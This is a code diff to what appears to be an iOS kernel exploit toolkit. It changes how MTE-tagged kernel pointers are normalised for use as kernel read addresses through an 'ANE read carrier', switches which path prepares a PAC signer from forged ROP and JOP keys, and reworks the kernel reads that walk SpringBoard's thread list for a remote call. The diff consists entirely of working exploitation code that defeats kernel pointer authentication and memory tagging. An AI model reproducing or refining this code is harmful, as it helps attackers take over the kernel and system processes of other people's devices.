@@ -616,9 +616,11 @@ static BOOL RCIsKernelPointer(uint64_t value) {
 }
 
 static uint64_t RCPointerForAccess(uint64_t raw) {
-    if (RCIsKernelPointer(raw)) return raw;
-    uint64_t canonical = RCCanonicalize(raw);
-    return (canonical & ~kDuoTagMask) | (raw & kDuoTagMask);
+    // Kernel MTE tags occupy bits 59:56 of stored pointers. Normalize the
+    // top byte to 0xff before using the pointer as a KRW read address; the
+    // ANE read carrier dereferences it directly and faults on a tagged
+    // non-canonical address.
+    return RCCanonicalize(raw) | kDuoTagMask;
 }
 
 static uint64_t RCDecodeSMRPointer(uint64_t raw) {
@@ -630,7 +632,9 @@ static uint64_t RCDecodeSMRPointer(uint64_t raw) {
         value &= ~0x1fULL;
     }
     uint64_t canonical = RCCanonicalize(value);
-    return (canonical & ~kDuoTagMask) | (raw & kDuoTagMask);
+    // Normalize the MTE tag nibble so the decoded table pointer can be used
+    // directly as a KRW read address.
+    return canonical | kDuoTagMask;
 }
 
 static BOOL RCReadPointer(uint64_t address, uint64_t *value,
@@ -8112,8 +8116,8 @@ static BOOL RCPreparePACSigner(uint64_t selfTask,
                                RCDuoPACSigner *signer, NSError **error) {
     const KRWDuoRemoteCallOffsets *o = &kKRWDuoRemoteCallOffsetsCurrent;
     RCInitializePACSigner(signer);
-    if (![NSProcessInfo.processInfo.arguments
-            containsObject:@"--rc-pac-signer-suspended-legacy"])
+    if ([NSProcessInfo.processInfo.arguments
+            containsObject:@"--rc-pac-signer-cooperative-legacy-opt-in"])
         return RCPrepareCooperativePACSigner(
             selfTask, ropKey, jopKey, signer, error);
     kern_return_t kr = thread_create(mach_task_self(), &signer->thread);
@@ -9455,8 +9459,10 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay,
     }
     targetListHead = targetTask + o->task_threads;
     if (!RCReadPointer(targetListHead, &targetThread,
-                       &operationError, @"SpringBoard first thread") ||
-        !RCReadPointer(targetThread + o->thread_t_tro, &targetTro,
+                       &operationError, @"SpringBoard first thread")) {
+        goto cleanup;
+    }
+    if (!RCReadPointer(targetThread + o->thread_t_tro, &targetTro,
                        &operationError, @"SpringBoard thread_ro") ||
         !RCReadPointer(targetThread + o->thread_task_threads + 8,
                        &targetPrev, &operationError,
